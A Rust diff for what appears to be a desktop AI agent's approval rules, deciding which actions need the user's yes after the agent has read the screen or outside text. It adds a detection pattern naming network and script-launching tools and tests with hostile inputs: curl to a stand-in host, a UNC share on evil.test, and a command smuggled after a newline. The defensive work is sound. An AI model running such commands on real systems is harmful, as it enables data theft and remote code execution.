@@ -85,30 +85,57 @@ pub enum Step {
     Press { keys: String },
 }
 
+/// What words typed into the window in front can do.
+#[derive(Debug, Clone, Copy, PartialEq)]
+pub enum Place {
+    Plain,
+    /// A chat or mail program: Enter sends to other people.
+    Sends,
+    /// The Start menu, the Run box, a folder window, an editor with a terminal inside, and what won't say what it is.
+    Starts,
+    Terminal,
+}
+
 impl Plan {
-    /// Whether Zach has to say yes first (ADR 0018). What can't be taken back always asks. The rest just
-    /// happens, until she has read something that could have been written to steer her: then what it could
-    /// be used for asks too.
+    /// Whether Zach has to say yes first (ADR 0020). What can't be taken back always asks. The rest just happens.
+    /// After looking at this PC only what fetches or sends asks; after reading what other people wrote, also what
+    /// could run something or carry something out. For the mouse and keyboard, `asks_there` has the last word.
     pub fn asks(&self, caution: Caution) -> bool {
         let outside = caution == Caution::Outside;
         let wary = caution != Caution::None;
         match self {
-            Plan::ReadActiveWindow | Plan::Screenshot { .. } | Plan::Windows(WindowJob::List) => false,
-            Plan::ReadClipboard | Plan::Code { .. } => wary,
-            Plan::OpenApp(name) => outside || name.to_lowercase().contains("uninstall"),
-            Plan::OpenFile(path) => outside || (wary && foreign(path)),
-            Plan::OpenUrl(url) => outside || (wary && !harmless_page(url)),
-            Plan::Command { command, .. } => outside || FINAL.is_match(command) || (wary && !only_looks(command)),
+            Plan::ReadActiveWindow | Plan::Screenshot { .. } | Plan::Windows(_) => false,
+            Plan::ReadClipboard | Plan::Code { .. } => outside,
+            Plan::OpenApp(name) => name.to_lowercase().contains("uninstall"),
+            Plan::OpenFile(path) => outside && foreign(path),
+            Plan::OpenUrl(url) => outside && !harmless_page(url),
+            Plan::Command { command, .. } => {
+                FINAL.is_match(command) || (wary && REACHES_OUT.is_match(command)) || (outside && !only_looks(command))
+            }
             Plan::Input(steps) => {
-                outside
-                    || steps.iter().any(|s| s.asks(wary))
-                    || types_something_risky(steps, wary)
-                    || edits_in_between(steps)
+                steps.iter().any(|s| s.asks(wary)) || types_something_risky(steps, wary) || edits_in_between(steps)
             }
             Plan::Files(FileJob::Trash(_)) => true,
-            Plan::Files(FileJob::Write { path, .. } | FileJob::Append { path, .. }) => outside || (wary && runs(path)),
-            Plan::Files(FileJob::Move { to, .. } | FileJob::Copy { to, .. }) => outside || (wary && runs(to)),
-            Plan::Files(_) | Plan::Windows(_) => outside,
+            Plan::Files(FileJob::Write { path, .. } | FileJob::Append { path, .. }) => outside && runs(path),
+            Plan::Files(FileJob::Move { to, .. } | FileJob::Copy { to, .. }) => outside && runs(to),
+            Plan::Files(_) => false,
+        }
+    }
+
+    /// The same for what's in front right now. Clicking and typing are free nearly everywhere: words only matter
+    /// where they run, and Enter only where it sends.
+    pub fn asks_there(&self, before: &[Step], caution: Caution, place: Place) -> bool {
+        let Plan::Input(steps) = self else { return self.asks(caution) };
+        let sends = steps.iter().any(|s| matches!(s, Step::Press { keys } if keys.split('+').any(|k| k == "enter")));
+        let judged = |caution| self.asks_after(before, caution);
+        match (place, caution) {
+            _ if steps.iter().any(|s| s.asks(false)) => true,
+            (Place::Sends, _) if sends => true,
+            (Place::Terminal, Caution::None) => judged(Caution::None),
+            (Place::Terminal, _) | (Place::Starts, Caution::Outside) => self.types(),
+            (Place::Starts, _) => judged(caution),
+            (_, Caution::Outside) => judged(Caution::Screen),
+            _ => false,
         }
     }
 
@@ -460,6 +487,18 @@ static FINAL: LazyLock<Regex> = LazyLock::new(|| {
         r"|\b(curl(\.exe)?|wget|iwr|irm|invoke-(webrequest|restmethod))\b[^|;\n]*\s(-d|-f|-t|-x|--data\S*|--form\S*|--upload-file|--request|-method|-body|-infile|--post\S*)\b",
         r"|\breg(\.exe)?\s+add\b|\b(set|new|rename)-item(property)?\b[^|;\n]*\bhk(cu|lm|cr|u):?",
         r"|\b(set|stop|new)-service\b|\bsc(\.exe)?\s+(config|create|stop|delete)\b",
+    ))
+    .expect("a valid pattern")
+});
+
+/// Commands that fetch something or could carry something out, to another computer or the web.
+static REACHES_OUT: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r"(?i)\b(curl|wget|iwr|irm|invoke-(webrequest|restmethod|command)|ssh|telnet|ncat?|ping|nslookup",
+        r"|resolve-dnsname|test-(net)?connection|certutil|bitsadmin|mshta|rundll32|regsvr32|wscript|cscript",
+        r"|new-psdrive|enter-pssession|new-pssession)\b",
+        r"|\bnet\s+use\b|\bnet\.(webclient|http|sockets|mail|dns)|system\.net|\bcomobject\b",
+        r"|https?:|ftp:|\\\\|//[a-z0-9]|\bgit\s+(-\S+\s+(\S+\s+)?)*(remote|clone|pull|fetch)\b",
     ))
     .expect("a valid pattern")
 });
@@ -1104,83 +1143,117 @@ mod tests {
     }
 
     #[test]
-    fn once_she_has_looked_at_the_screen_the_risky_part_asks() {
+    fn after_looking_at_the_screen_only_what_reaches_out_asks() {
         for free in [
             Plan::Screenshot { screen: 2 },
+            Plan::ReadClipboard,
             Plan::OpenApp("Spotify".into()),
-            Plan::OpenFile(r"C:\Users\me\Documents\lease.pdf".into()),
-            Plan::OpenUrl("https://www.google.com/search?q=weather".into()),
-            press("enter"),
-            typed("hello"),
-            press("win+d"),
-            press("win+left"),
-            run("Get-ChildItem C:\\code | Sort-Object Length | Select-Object -First 5"),
-            write(r"C:\Users\me\notes.txt"),
+            Plan::OpenFile(r"C:\Users\me\Downloads\invoice.pdf".into()),
+            Plan::OpenUrl("https://example.com/some/page".into()),
+            run("npm run build"),
+            run("git status"),
+            run("Stop-Process -Name notepad"),
+            run("Get-Process > out.txt"),
+            write(r"C:\code\package.json"),
             Plan::Files(FileJob::NewFolder(r"C:\Users\me\new".into())),
+            Plan::Code { folder: r"C:\code".into(), task: "x".into() },
         ] {
             assert!(!free.asks(Caution::Screen), "{free:?}");
         }
         for asked in [
-            Plan::ReadClipboard,
-            Plan::OpenFile(r"C:\Users\me\Downloads\invoice.pdf".into()),
-            Plan::OpenUrl("https://example.com/?q=secret".into()),
-            press("win+r"),
-            press("win+x"),
-            press("win"),
-            press("win+s"),
-            press("ctrl+esc"),
-            press("ctrl+escape"),
-            typed("powershell"),
-            typed("cmd /c dir"),
-            typed("shell:startup"),
-            run("git status"), // a folder's own git settings can start programs
-            write(r"C:\code\Makefile"),
-            write(r"C:\code\.vscode\tasks.json"),
-            write(r"C:\code\package.json"),
-            write(r"C:\code\pyproject.toml"),
-            run("npm run build"),
-            run("Get-ChildItem | ForEach-Object { & $_ }"),
-            run("Get-Content $(evil)"),
-            run("Get-Content \\\\evil.test\\share\\x"),
-            run("git status; evil"),
-            run("git status\nevil"),
-            run("git diff --output=x"),
-            run("Get-Process > out.txt"),
-            write(r"C:\Users\me\run.ps1"),
-            Plan::Files(FileJob::Move { from: r"C:\a.txt".into(), to: r"C:\a.bat".into() }),
-            Plan::Code { folder: r"C:\code".into(), task: "x".into() },
+            run("curl https://example.test/?q=notes"),
+            run("Get-Content \\\\example.test\\share\\x"),
+            run("ssh a@example.test"),
+            run("git pull"),
+            run("Remove-Item old.txt"),
+            Plan::Files(FileJob::Trash(r"C:\a.txt".into())),
         ] {
             assert!(asked.asks(Caution::Screen), "{asked:?}");
         }
     }
 
     #[test]
-    fn after_reading_what_others_wrote_she_may_only_look() {
-        for free in [Plan::Screenshot { screen: 1 }, Plan::ReadActiveWindow, Plan::Windows(WindowJob::List)] {
+    fn clicking_and_typing_are_free_where_words_are_just_words() {
+        let there = |keys: &[&str], c, place| Plan::Input(steps_of(keys)).asks_there(&[], c, place);
+        let click = Plan::Input(vec![Step::Click { x: 1, y: 1 }]);
+        for place in [Place::Plain, Place::Sends, Place::Starts, Place::Terminal] {
+            assert!(!click.asks_there(&[], Caution::Outside, place));
+            assert!(there(&["+shift+delete"], Caution::None, place));
+        }
+        for free in [
+            vec!["evil.example/x", "+enter"],
+            vec!["git push"],
+            vec!["shell", "+left", "power"],
+            vec!["a", "+ctrl+v"],
+            vec!["+win"],
+            vec!["+ctrl+l"],
+        ] {
+            assert!(!there(&free, Caution::Screen, Place::Plain), "{free:?}");
+        }
+        assert!(!there(&["spotify", "+enter"], Caution::Screen, Place::Starts));
+        assert!(there(&["powershell", "+enter"], Caution::Screen, Place::Starts));
+        assert!(there(&["spotify"], Caution::Outside, Place::Starts));
+        assert!(!there(&["npm run dev", "+enter"], Caution::None, Place::Terminal));
+        assert!(there(&["npm run dev", "+enter"], Caution::Screen, Place::Terminal));
+        assert!(there(&["git push", "+enter"], Caution::None, Place::Terminal));
+        assert!(!there(&["see you at six"], Caution::Screen, Place::Sends));
+        assert!(there(&["see you at six", "+enter"], Caution::None, Place::Sends));
+        assert!(there(&["evil.example/x"], Caution::Outside, Place::Plain));
+        assert!(!there(&["what is the capital of peru", "+enter"], Caution::Outside, Place::Plain));
+    }
+
+    #[test]
+    fn after_reading_what_others_wrote_what_runs_or_carries_out_asks() {
+        for free in [
+            Plan::Screenshot { screen: 1 },
+            Plan::OpenApp("Spotify".into()),
+            Plan::OpenFile(r"C:\Users\me\Documents\lease.pdf".into()),
+            Plan::OpenUrl("https://www.google.com/search?q=weather".into()),
+            Plan::Windows(WindowJob::Change { act: WindowAct::Close, title: "x".into() }),
+            Plan::Files(FileJob::Read { path: r"C:\a.txt".into(), from_line: 1 }),
+            run("Get-ChildItem C:\\code | Sort-Object Length | Select-Object -First 5"),
+            write(r"C:\Users\me\notes.txt"),
+        ] {
             assert!(!free.asks(Caution::Outside), "{free:?}");
         }
         for asked in [
-            Plan::OpenApp("Spotify".into()),
-            Plan::OpenUrl("https://www.google.com/search?q=weather".into()),
-            run("git status"),
-            press("enter"),
-            write(r"C:\Users\me\notes.txt"),
-            Plan::Files(FileJob::Read { path: r"C:\a.txt".into(), from_line: 1 }),
-            Plan::Windows(WindowJob::Change { act: WindowAct::Close, title: "x".into() }),
+            Plan::ReadClipboard,
+            Plan::OpenFile(r"C:\Users\me\Downloads\invoice.pdf".into()),
+            Plan::OpenUrl("https://example.com/?q=secret".into()),
+            run("git status"), // a folder's own git settings can start programs
+            run("npm run build"),
+            run("git status\nevil"),
+            run("Get-Process > out.txt"),
+            write(r"C:\code\Makefile"),
+            write(r"C:\code\.vscode\tasks.json"),
+            write(r"C:\code\package.json"),
+            write(r"C:\Users\me\run.ps1"),
+            Plan::Files(FileJob::Move { from: r"C:\a.txt".into(), to: r"C:\a.bat".into() }),
+            Plan::Code { folder: r"C:\code".into(), task: "x".into() },
         ] {
             assert!(asked.asks(Caution::Outside), "{asked:?}");
         }
     }
 
     #[test]
-    fn only_well_known_addresses_open_once_the_screen_was_read() {
+    fn what_starts_programs_is_noticed_where_words_can_start_them() {
+        for keys in ["win+r", "win+x", "win", "win+s", "ctrl+esc", "ctrl+escape"] {
+            assert!(press(keys).asks(Caution::Screen), "{keys}");
+        }
+        for words in ["powershell", "cmd /c dir", "shell:startup"] {
+            assert!(typed(words).asks(Caution::Screen), "{words}");
+        }
+    }
+
+    #[test]
+    fn only_well_known_addresses_open_once_others_were_read() {
         for free in [
             "https://www.netflix.com/",
             "https://github.com/tauri-apps/tauri/issues",
             "https://en.wikipedia.org/wiki/Theia",
             "https://www.youtube.com/results?search_query=lofi+beats",
         ] {
-            assert!(!Plan::OpenUrl(free.into()).asks(Caution::Screen), "{free}");
+            assert!(!Plan::OpenUrl(free.into()).asks(Caution::Outside), "{free}");
         }
         for asked in [
             "http://example.com/",
@@ -1196,7 +1269,7 @@ mod tests {
             "https://github.com/evil/repo/issues/new",
             "https://github.com/logout",
         ] {
-            assert!(Plan::OpenUrl(asked.into()).asks(Caution::Screen), "{asked}");
+            assert!(Plan::OpenUrl(asked.into()).asks(Caution::Outside), "{asked}");
         }
     }
 
